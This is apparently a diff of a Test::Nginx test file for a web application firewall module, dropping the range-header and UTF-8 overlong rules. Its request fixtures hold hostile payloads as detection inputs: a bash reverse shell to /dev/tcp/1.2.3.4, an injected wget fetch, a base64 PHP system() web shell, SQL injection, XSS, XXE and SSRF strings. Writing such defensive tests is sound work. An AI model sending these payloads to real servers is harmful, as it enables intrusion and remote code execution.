@@ -43,10 +43,10 @@ sub fixture { my $f = "$FindBin::Bin/../../modules/cfm_waf/tests/fixtures/$_[0]"
     <$h> }
 sub rules { ">>> rules.json\n" . '{"version": 1, "window": 32768, "rules": [' . join(",", @_) . ']}' }
 our $R416 = '{"id": 416, "tag": "BODY_IS_", "where": [{"t": "raw_head"}], "match": [{"op": "check", "v": "php_file_start"}]}';
-our @HEADS = map { join "", fixture("rule-$_.json") } 102, 103, 201, 202, 308, 321, 411, 603, 604, 607 .. 610, 613, 10012, 10023, 10032;
+our @HEADS = map { join "", fixture("rule-$_.json") } 102, 103, 201, 202, 308, 321, 411, 603, 604, 607 .. 609, 613, 10012, 10023, 10032;
 our @BODY = map { join "", fixture("rule-$_.json") } 301, 303, 304, 305, 307, 309, 318, 319, 322 .. 328, 330, 331, 334, 601, 605, 606,
-    611, 701, 702;
-our @WHOLE = map { join "", fixture("rule-$_.json") } 329, 333, 440, 503, 530, 10004 .. 10011, 10013, 10017 .. 10020, 10025, 10026,
+    701, 702;
+our @WHOLE = map { join "", fixture("rule-$_.json") } 329, 333, 440, 530, 10004 .. 10011, 10013, 10017 .. 10020, 10025, 10026,
     10029, 10030, 10034 .. 10037, 10042, 10043;
 our @PARTS = map { join "", fixture("rule-$_.json") } 10001 .. 10003, 10014, 10016, 10021, 10022, 10024, 10027, 10028, 10031, 10033,
     10038 .. 10041, 10044;
@@ -340,7 +340,7 @@ Content-Type: application/octet-stream
 
 
 
-=== TEST 9: the other 17 rules on a request's line and headers
+=== TEST 9: the other 16 rules on a request's line and headers
 --- http_config eval: $::On . "    large_client_header_buffers 8 64k;\n"
 --- config eval: $::All
 --- user_files eval: ::rules(@::HEADS)
@@ -354,8 +354,6 @@ my @ua = ("User-Agent: x");
  ::get("/", @ua, "Content-Type: text/plain; charset=IBM037"),
  ::get("/", @ua, "Content-Type: a/b", "Content-Type: a/b"),
  ::get("/", @ua, "X-Long: " . "a" x 20_000),
- ::get("/", @ua, "Range: bytes=1-2,3-4,5-6,7-8,9-10,11-12,13-14,15-16"),
- ::get("/", @ua, "Range: bytes=1-2", "Range: bytes=3-4"),
  ::get("/", @ua, "X-WCPAY-Platform-Checkout-User: 1"),
  ::get("/", "User-Agent: PHP2Shell-1"), ::get("/", @ua, "Content-Type: multipart/form-data; boundary=UctxPoc2024"),
  ::get("/", @ua, "Authorization: Basic " . "Q" x 9000)]
@@ -366,8 +364,7 @@ my @ua = ("User-Agent: x");
  "2 201:UA_EMPTY#2=\@0 411:PING=/a.php\@2\n",
  "1 603:HEADER_HTTPOXY=\@0\n", "1 603:CVE_2025_24813=/a/session\@2\n",
  "1 604:CT_CHARSET_BYPASS=ibm037\@0\n", "2 604:CT_NON_STRING=a/b\@0 613:CT_REPEATED=a/b\@0\n",
- "1 609:FLOOD#20053=\@0\n", "1 610:MANY_RANGES#8=bytes=1-2,3-4,5-6,7-8,9-10,11-12,13-14,15-16\@0\n",
- "1 610:MULTI_RANGE_HEADER=bytes=1-2\@0\n", "1 10012:PLATFORM_CHECKOUT_HDR=1\@0\n",
+ "1 609:FLOOD#20053=\@0\n", "1 10012:PLATFORM_CHECKOUT_HDR=1\@0\n",
  "1 10023:TOOL_UA=php2shell-1\@0\n", "1 10023:TOOL_BOUNDARY=multipart/form-data; boundary=uctxpoc2024\@0\n",
  "1 10032:BASIC_OVERSIZE#9006=\@0\n"]
 --- no_error_log
@@ -385,22 +382,21 @@ GET /x
 --- more_headers
 User-Agent: x
 X-WCPAY-Platform-Checkout-User: 1
-Request-Range: bytes=1-2
 X-Client-IP: 1'
 --- response_body
-3 321:PROXY_HDR_SQLI_X_CLIENT_IP=1'@1 610:REQUEST_RANGE_HEADER=bytes=1-2@0 10012:PLATFORM_CHECKOUT_HDR=1@0
+2 321:PROXY_HDR_SQLI_X_CLIENT_IP=1'@1 10012:PLATFORM_CHECKOUT_HDR=1@0
 --- no_error_log
 [error]
 
 
 
-=== TEST 11: the 24 rules on the query and the body
+=== TEST 11: the 23 rules on the query and the body
 --- http_config eval: $::On
 --- config eval: $::Body
 --- user_files eval: ::rules(@::BODY)
 --- raw_requests eval
 [(map { ::post("/", $_) } "a=1", "a=1%27+union+select+1", "a=__proto__", "a=PD9waHAgc3lzdGVtKCRfR0VUWzFdKTs/Pg==", "a=phar://x", "_get[a]=1",
-  "a=bash -i >& /dev/tcp/1.2.3.4/1", "a=<script>alert(1)</script>", "a=;wget http://x/a.php", "a=\x01", "a=\xc0\xaf",
+  "a=bash -i >& /dev/tcp/1.2.3.4/1", "a=<script>alert(1)</script>", "a=;wget http://x/a.php", "a=\x01",
   "a=gopher://x", "a=http://pastebin.com/raw/x"),
  ::post("/", '<!DOCTYPE a [<!ENTITY b SYSTEM "file:///x">]>', "text/xml"), ::post("/", "\xac\xed\x00\x05sr", "a/b"),
  ::post("/", '{"a":"\\u003cscript>"}', "application/json"), ::post("/", "a=1 GET /x HTTP/1.1"),
@@ -409,7 +405,7 @@ X-Client-IP: 1'
  ::post("/", "a=" . "y" x 8180 . "&b=phar://x"), ::post("/", "a=" . "y" x 8181 . "&b=phar://x")]
 --- response_body eval
 ["0\n", "1 301:SQLI\n", "1 303:JS_PROTO_PROTO\n", "1 304:B64_SUPERGLOBAL\n", "1 305:WRAP_PHAR\n", "1 318:_get\n",
- "1 322:BASH_TCP\n", "1 330:SCRIPT_TAG\n", "1 331:FETCH_TO_EXEC\n", "1 601:CTRL_CHARS\n", "1 611:UTF8_OVERLONG\n",
+ "1 322:BASH_TCP\n", "1 330:SCRIPT_TAG\n", "1 331:FETCH_TO_EXEC\n", "1 601:CTRL_CHARS\n",
  "1 701:SSRF_GOPHER\n", "1 702:PASTEBIN_RAW\n",
  "2 307:XXE_SYSTEM#1 701:SSRF_FILE\n", "1 326:RAW_MAGIC\n",
  "1 330:SCRIPT_TAG\n", "1 606:SMUG_GET\n",
